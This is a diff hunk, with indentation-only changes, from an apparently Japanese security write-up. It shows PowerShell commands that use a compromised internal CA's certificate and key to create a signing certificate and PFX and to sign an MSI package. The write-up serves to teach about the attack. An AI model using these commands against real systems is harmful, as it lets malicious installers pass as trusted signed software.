@@ -53,8 +53,8 @@ light.exe -out C:\tmp\Ethereal\rick.msi C:\tmp\wix.wixobj
 対象の workflow は、侵害された内部 CA によって署名された package を受け入れていました。write-up では、復元された `MyCA.cer`/`MyCA.pvk` から signing certificate を導出し、PFX を作成して MSI に署名しました:<sup>[[1]](#references)</sup>
 ```powershell
 makecert.exe -n "CN=Ethereal" -pe -cy end `
--ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
--sv C:\tmp\rick.pvk C:\tmp\rick.cer
+  -ic C:\tmp\MyCA.cer -iv C:\tmp\MyCA.pvk -sky signature `
+  -sv C:\tmp\rick.pvk C:\tmp\rick.cer
 pvk2pfx.exe -pvk C:\tmp\rick.pvk -spc C:\tmp\rick.cer -pfx C:\tmp\rick.pfx
 signtool.exe sign /f C:\tmp\rick.pfx C:\tmp\Ethereal\rick.msi
 ```
